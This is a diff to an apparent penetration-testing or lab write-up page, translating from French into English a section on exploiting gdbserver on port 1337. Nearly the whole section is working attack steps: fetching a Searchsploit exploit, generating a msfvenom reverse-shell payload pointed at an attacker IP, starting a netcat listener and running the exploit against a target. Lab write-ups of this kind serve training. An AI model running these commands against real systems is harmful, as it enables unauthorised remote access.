@@ -6,29 +6,29 @@ icon: bug
 
 ## Port 1337 - gdbserver
 
-Un exploit pour gdbserver est disponible sur **Searchsploit** :
+An exploit for gdbserver is available on **Searchsploit**:
 
 <figure><img src="../.gitbook/assets/image (948).png" alt=""><figcaption></figcaption></figure>
 
-**Exploitation de gdbserver :**
+**Operation of gdbserver:**
 
 ```bash
 searchsploit -m linux/remote/50539.py
 ```
 
-1. Générer un shell inversé :
+1. Generate a reverse shell:
 
 ```bash
 msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.7 LPORT=443 PrependFork=true -o rev.bin
 ```
 
-2. Démarrer un listener sur le port 443 :
+2. Start a listener on port 443:
 
 ```bash
 nc -nvlp 443
 ```
 
-3. Exécuter l’exploit :
+3. Run the exploit:
 
 ```bash
 python3 exploit.py 10.10.11.125:1337 rev.bin
